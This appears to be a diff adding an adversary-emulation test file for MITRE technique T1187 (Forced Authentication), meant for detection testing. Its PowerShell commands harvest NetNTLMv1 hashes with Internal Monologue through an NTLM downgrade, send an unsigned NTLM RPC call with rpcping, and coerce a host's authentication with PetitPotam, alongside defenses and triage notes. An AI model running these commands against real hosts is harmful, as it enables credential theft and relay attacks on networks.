@@ -1,0 +1,185 @@
+attack_technique: T1187
+display_name: Forced Authentication
+tactics:
+  - credential-access
+description: Adversaries make users or hosts authenticate to machines they control (coercion through RPC interfaces,
+  NTLM downgrades, crafted links) so they can capture or relay the credentials.
+defenses:
+  - SMB and LDAP signing, Extended Protection for Authentication and disabling NTLM where possible.
+  - Blocking outbound SMB and WebDAV, and patching coercion interfaces (EFSRPC).
+tests:
+  - id: 36a85287-3a1a-4e77-95be-6ae0797b98b9
+    name: NetNTLMv1 responses collected with Internal Monologue
+    description: 'Runs Internal Monologue through PowerSharpPack: it temporarily downgrades NTLM settings, impersonates
+      logged-on users and has the local NTLM provider answer a fixed challenge, giving crackable NetNTLMv1 responses
+      without reading LSASS memory.'
+    source:
+      type: art
+      art_guid: 7f06b25c-799e-40f1-89db-999c9cc84317
+      art_name: WinPwn - PowerSharpPack - Retrieving NTLM Hashes without Touching LSASS
+      changes: The script comes from the manifest pinned to a fixed commit (ART loads it from master); needs administrator
+        rights for the downgrade (ART does not say so); the runner also saves and restores the three NTLM values the
+        downgrade changes, in case the tool's own restore fails; the output holds hashes, so it is kept out of reports;
+        success checks the tool printed at least one response.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: invoke-internalmonologue
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\Lsa
+        value: LmCompatibilityLevel
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\Lsa\MSV1_0
+        value: NtlmMinClientSec
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\Lsa\MSV1_0
+        value: RestrictSendingNTLMTraffic
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        # The downgrade changes LmCompatibilityLevel, NtlmMinClientSec and RestrictSendingNTLMTraffic; the runner restores them
+        . "#{tool:invoke-internalmonologue}"
+        $out = Invoke-Internalmonologue -command "-Downgrade true -impersonate true -restore true" | Out-String
+        $n = ([regex]::Matches($out, "::")).Count
+        Write-Output "Internal Monologue returned $n response line(s)"
+        if ($n -lt 1) { exit 1 }
+        exit 0
+    success_criteria: At least one NetNTLM response is printed.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Hosts or domain controllers authenticating to unexpected machines (EFSRPC calls such as EfsRpcOpenFileRaw,
+        NTLM authentications to workstations), NTLM downgrade registry changes (LmCompatibilityLevel), and NTLMSSP
+        traffic to unusual ports.
+      false_positives: Rare outside penetration tests; some backup and monitoring tools authenticate to many hosts.
+    references:
+      - https://attack.mitre.org/techniques/T1187/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1187/T1187.yaml
+
+  - id: 6a5a14ed-1ec1-4c95-b61e-616d4d86f192
+    name: NTLM-authenticated RPC call sent with rpcping
+    description: Uses rpcping to make an RPC connection with NTLM authentication and no signing to a TCP port, the
+      kind of call that lets an attacker relay the credentials.
+    source:
+      type: art
+      art_guid: 81cfdd7f-1f41-4cc5-9845-bb5149438e37
+      art_name: Trigger an authenticated RPC call to a target server with no Sign flag set
+      changes: Starts its own listener on the loopback port so there is something to call (ART calls a port where
+        nothing listens); success checks the listener received an NTLMSSP message from rpcping.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      custom_port:
+        description: Loopback port to call.
+        type: integer
+        default: '9997'
+      server_ip:
+        description: Address rpcping calls (the listener is on loopback).
+        type: string
+        default: 127.0.0.1
+    execute:
+      shell: powershell
+      command: |
+        $port = [int]"#{custom_port}"
+        $l = [Net.Sockets.TcpListener]::new([Net.IPAddress]::Loopback, $port)
+        $l.Start()
+        $p = Start-Process -FilePath rpcping.exe -ArgumentList "-s #{server_ip} -e $port /a connect /u NTLM" -PassThru -WindowStyle Hidden
+        $got = ""
+        for ($i = 0; $i -lt 20 -and -not $got; $i++) {
+          if ($l.Pending()) { $c = $l.AcceptTcpClient(); $c.ReceiveTimeout = 5000; $buf = New-Object byte[] 4096
+            try { $n = $c.GetStream().Read($buf, 0, $buf.Length); $got = [Text.Encoding]::ASCII.GetString($buf, 0, $n) } catch { }; $c.Close() }
+          Start-Sleep -Milliseconds 500
+        }
+        $l.Stop()
+        $p.WaitForExit(10000) | Out-Null
+        if (-not $p.HasExited) { Stop-Process -Id $p.Id -Force }
+        if ($got -notmatch "NTLMSSP") { Write-Error "no NTLM authentication arrived"; exit 1 }
+        Write-Output "rpcping sent an NTLMSSP message to port $port"
+        exit 0
+    success_criteria: The listener receives an NTLMSSP message.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Hosts or domain controllers authenticating to unexpected machines (EFSRPC calls such as EfsRpcOpenFileRaw,
+        NTLM authentications to workstations), NTLM downgrade registry changes (LmCompatibilityLevel), and NTLMSSP
+        traffic to unusual ports. rpcping.exe with /u NTLM.
+      false_positives: Rare outside penetration tests; some backup and monitoring tools authenticate to many hosts.
+    references:
+      - https://attack.mitre.org/techniques/T1187/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1187/T1187.yaml
+
+  - id: 830c04b8-9813-4885-9656-80a47f526616
+    name: Host coerced to authenticate with PetitPotam (EFSRPC)
+    description: 'Runs PetitPotam, which calls the EFSRPC interface on a target server so that it authenticates to
+      a capture server: used to relay a domain controller''s credentials.'
+    source:
+      type: art
+      art_guid: 485ce873-2e65-4706-9c7e-ae3ab9e14213
+      art_name: PetitPotam
+      changes: PetitPotam comes from the manifest, pinned to the commit ART uses; captureServerIP and targetServerIP
+        have no defaults (ART's are made-up addresses) and must be lab hosts you control; success checks PetitPotam
+        ran without an error exit.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      captureServerIP:
+        description: Host the target should authenticate to (a lab host you control). Required.
+        type: string
+        default: ''
+      targetServerIP:
+        description: Host to coerce (a lab host). Required.
+        type: string
+        default: ''
+      efsApi:
+        description: EFSRPC function number PetitPotam uses.
+        type: integer
+        default: '1'
+    dependencies:
+      - tool: petitpotam
+      - check: if ("#{captureServerIP}" -and "#{targetServerIP}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: captureServerIP and targetServerIP are set
+    execute:
+      shell: powershell
+      command: |
+        $out = & "#{tool:petitpotam}" #{captureServerIP} #{targetServerIP} #{efsApi} 2>&1 | Out-String
+        $out
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        exit 0
+    success_criteria: PetitPotam runs against the target and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Hosts or domain controllers authenticating to unexpected machines (EFSRPC calls such as EfsRpcOpenFileRaw,
+        NTLM authentications to workstations), NTLM downgrade registry changes (LmCompatibilityLevel), and NTLMSSP
+        traffic to unusual ports.
+      false_positives: Rare outside penetration tests; some backup and monitoring tools authenticate to many hosts.
+    references:
+      - https://attack.mitre.org/techniques/T1187/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1187/T1187.yaml
